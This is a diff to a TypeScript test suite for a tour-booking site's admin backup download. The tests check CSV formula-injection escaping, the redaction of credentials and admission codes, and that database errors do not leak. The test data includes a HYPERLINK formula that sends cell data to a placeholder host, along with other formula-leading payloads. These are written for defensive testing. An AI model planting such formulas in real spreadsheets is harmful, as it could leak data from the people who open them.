@@ -59,7 +59,7 @@ describe('admin subscriber removal (#8)',()=>{
 function unzipFirst(buf:Buffer){const method=buf.readUInt16LE(8),size=buf.readUInt32LE(18),nameLen=buf.readUInt16LE(26),extra=buf.readUInt16LE(28);const data=buf.subarray(30+nameLen+extra,30+nameLen+extra+size);return (method===8?inflateRawSync(data):data).toString('utf8');}
 describe('CSV formula injection (#46)',()=>{
  it('neutralises formula-leading text in the full backup but keeps numbers restorable',async()=>{
-  state.q.mockImplementation(async(sql:string)=>sql.includes('information_schema.tables')?[{table_name:'bookings'}]:sql.includes('information_schema.columns')?[{column_name:'name'},{column_name:'total'},{column_name:'meta'}]:sql.startsWith('SELECT * FROM')?[{name:'=HYPERLINK("https://x.test/?"&C2,"open")',total:'-100',meta:{a:1}},{name:'\t=1+1',total:-5,meta:null},{name:'@SUM(A1)',total:'5',meta:null}]:[]);
+  state.q.mockImplementation(async(sql:string)=>sql.includes('information_schema.tables')?[{table_name:'bookings'}]:sql.includes('information_schema.columns')?[{column_name:'name'},{column_name:'total'},{column_name:'meta'}]:sql.includes('FROM "bookings"')?[{name:'=HYPERLINK("https://x.test/?"&C2,"open")',total:'-100',meta:{a:1}},{name:'\t=1+1',total:-5,meta:null},{name:'@SUM(A1)',total:'5',meta:null}]:[]);
   const response=await backup(new Request('https://urbangangtour.co.ke/api/admin/backup'));expect(response.status).toBe(200);
   const csv=unzipFirst(Buffer.from(await response.arrayBuffer()));
   expect(csv).toContain(`"'=HYPERLINK(""https://x.test/?""&C2,""open"")"`);expect(csv).toContain(`"'\t=1+1"`);expect(csv).toContain(`"'@SUM(A1)"`);
@@ -82,5 +82,54 @@ describe('holder contact audit (#47)',()=>{
   expect((await holder(new Request('https://urbangangtour.co.ke/api/admin/tickets/TKT-X/holder'),{params:Promise.resolve({code:'TKT-X'})})).status).toBe(200);
   const [sql,args]=state.q.mock.calls[1];expect(sql).toContain("VALUES ($1,'holder_contact_access',$2)");expect(args[0]).toBe('crew@example.test');
   expect(JSON.parse(args[1])).toEqual({code:'TKT-X',via:'gate',session:sessionIdHash('a'.repeat(64))});expect(args[1]).not.toContain('a'.repeat(64));
+ });
+});
+
+describe('private spreadsheet downloads',()=>{
+ const download=()=>backup(new Request('https://urbangangtour.co.ke/api/admin/backup'));
+ it('omits credential tables and protects payment fields and nested credentials',async()=>{
+  const blocked=['admin_integrations','admin_sessions','customer_passkey_accounts','urban_news_provider_keys','customer_security_email_outbox','organizer_reset_tokens','push_subscriptions'];
+  const row={total:4500,authorization_url:'private-link',lease_token:'private-lease',secret:'private-secret',pass_hash:'private-hash',context:{items:[{apiKey:'private-api',name:'public-name'}]},name:'  =1+2'};
+  state.q.mockImplementation(async(sql:string)=>{
+   if(sql.includes('information_schema.tables'))return [...blocked,'orders'].map(table_name=>({table_name}));
+   if(sql.includes('information_schema.columns'))return Object.keys(row).map(column_name=>({column_name}));
+   if(sql.includes('FROM "orders"'))return [row];
+   return [];
+  });
+  const response=await download();
+  expect(response.status).toBe(200);
+  expect(response.headers.get('cache-control')).toContain('no-store');
+  const csv=unzipFirst(Buffer.from(await response.arrayBuffer()));
+  expect(csv).not.toContain('private-');
+  expect(csv).toContain('public-name');
+  expect(csv).toContain('4500');
+  expect(csv).toContain("'  =1+2");
+  expect(csv.match(/\[REDACTED\]/g)).toHaveLength(5);
+  const calls=JSON.stringify(state.q.mock.calls);
+  for(const table of blocked)expect(calls).not.toContain(table);
+  expect(state.q.mock.calls[2][0]).toContain(`'[REDACTED]' AS "authorization_url"`);
+  expect(state.q.mock.calls[3][0]).toContain('full_backup_download');
+ });
+ it('keeps attendance records without exporting usable admission codes',async()=>{
+  state.q.mockResolvedValueOnce([{table_name:'tickets'}])
+   .mockResolvedValueOnce([{column_name:'code'},{column_name:'event_id'}])
+   .mockResolvedValueOnce([{code:'private-entry-code',event_id:'tour-stop'}]);
+  const response=await download();
+  const csv=unzipFirst(Buffer.from(await response.arrayBuffer()));
+  expect(csv).toContain('tour-stop');
+  expect(csv).not.toContain('private-entry-code');
+  expect(state.q.mock.calls[2][0]).toContain(`'[REDACTED]' AS "code"`);
+ });
+ it.each([0,1,2,3])('stops without leaking driver errors when export step %i fails',async step=>{
+  const results=[[{table_name:'orders'}],[{column_name:'total'}],[{total:4500}],[]];
+  let index=0;
+  state.q.mockImplementation(async()=>{
+   if(index===step)throw Error('private database message');
+   return results[index++];
+  });
+  const response=await download();
+  expect(response.status).toBe(503);
+  expect(response.headers.has('content-disposition')).toBe(false);
+  expect(await response.text()).not.toContain('private database message');
  });
 });
